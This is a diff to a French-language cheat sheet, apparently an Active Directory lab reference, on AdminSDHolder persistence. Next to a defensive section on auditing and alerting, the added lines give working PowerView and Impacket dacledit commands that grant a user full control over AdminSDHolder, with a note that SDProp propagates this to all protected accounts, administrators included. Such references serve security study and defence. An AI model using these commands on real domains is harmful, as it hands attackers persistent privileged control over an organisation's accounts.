@@ -37,4 +37,6 @@ sections:
       - "**Parade** : auditer cet objet, alerter sur toute écriture, comparer les droits des comptes protégés à une liste de référence."
   - titre: Outils
     points:
-      - "PowerView `Add-DomainObjectAcl -TargetIdentity AdminSDHolder -PrincipalIdentity utilisateur -Rights All`"
+
+      - "PowerView `Add-DomainObjectAcl -TargetIdentity AdminSDHolder -PrincipalIdentity utilisateur -Rights All -Verbose` ; la propagation SDProp (toutes les 60 minutes) recopie le descripteur sur tous les comptes protégés — administrateurs compris."
+      - "Impacket : `impacket-dacledit -action write -target 'CN=AdminSDHolder,CN=System,DC=domaine,DC=lab' -principal utilisateur -rights FullControl domaine.lab/utilisateur:motdepasse@10.0.0.10` ; retirer l'ACE ensuite avec `-action remove`."
